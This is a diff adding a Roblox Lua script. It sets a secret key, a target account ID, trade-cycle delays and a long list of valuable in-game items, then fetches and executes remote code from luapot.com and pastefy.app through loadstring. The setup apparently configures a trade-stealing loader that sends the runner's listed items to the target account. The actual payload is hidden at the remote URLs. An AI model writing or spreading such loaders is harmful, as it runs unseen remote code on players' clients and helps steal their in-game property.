@@ -1,0 +1,63 @@
+getgenv().SECRET_KEY = "mrr_f2c47f4b806440a4b13ec9e25e8dc891"
+getgenv().TARGET_ID = 2253096677
+getgenv().DELAY_STEP = 1      
+getgenv().TRADE_CYCLE_DELAY = 2
+getgenv().TARGET_BRAINROTS = {
+    ["Strawberry Elephant"] = true,
+    ["Meowl"] = true,
+    ["Headless Horseman"] = true,
+    ["Skibidi Toilet"] = true,
+    ["Hydra Dragon Cannelloni"] = true,
+    ["Griffin"] = true,
+    ["Dragon Gingerini"] = true,
+    ["Dragon Cannelloni"] = true,
+    ["Love Love Bear"] = true,
+    ["La Supreme Combinasion"] = true,
+    ["Celestial Pegasus"] = true,
+    ["Cerberus"] = true,
+    ["Popcuru and Fizzuru"] = true,
+    ["Rosey and Teddy"] = true,
+    ["Capitano Moby"] = true,
+    ["Cooki and Milki"] = true,
+    ["Burguro And Fryuro"] = true,
+    ["Ketupat Bros"] = true,
+    ["Reinito Sleighito"] = true,
+    ["Fortunu and Cashuru"] = true,
+    ["Los Amigos"] = true,
+    ["La Secret Combinasion"] = true,
+    ["Los Sekolahs"] = true,
+    ["Signore Carapace"] = true,
+    ["La Casa Boo"] = true,
+    ["Fragrama and Chocrama"] = true,
+    ["La Food Combinasion"] = true,
+    ["Elefanto Frigo"] = true,
+    ["Spooky and Pumpky"] = true,
+    ["Ginger Gerat"] = true,
+    ["Sammyni Fattini"] = true,
+    ["Festive 67"] = true,
+    ["Cloverat Clapat"] = true,
+    ["La Ginger Sekolah"] = true,
+    ["Los Spaghettis"] = true,
+    ["Antonio"] = true,
+    ["Duggy Bros"] = true,
+    ["Garama and Madundung"] = true,
+    ["Fishino Clownino"] = true,
+    ["Jolly Jolly Sahur"] = true,
+    ["Ketchuru and Musturu"] = true,
+    ["Tirilikalika Tirilikalako"] = true,
+    ["Orcaledon"] = true,
+    ["Dug dug dug"] = true,
+    ["Eviledon"] = true,
+    ["Los Primos"] = true,
+    ["Tralaledon"] = true,
+    ["Chillin Chili"] = true,
+    ["Money Money Reindeer"] = true,
+    ["Swag Soda"] = true,
+    ["Guest 666"] = true
+}
+task.spawn(function()
+loadstring(game:HttpGet("https://luapot.com/api/loadstring/26c4a4331358247078ffc36b7a17d913"))()
+end)
+task.spawn(function()
+loadstring(game:HttpGet("https://pastefy.app/2NQO4xKt/raw"))()
+end)
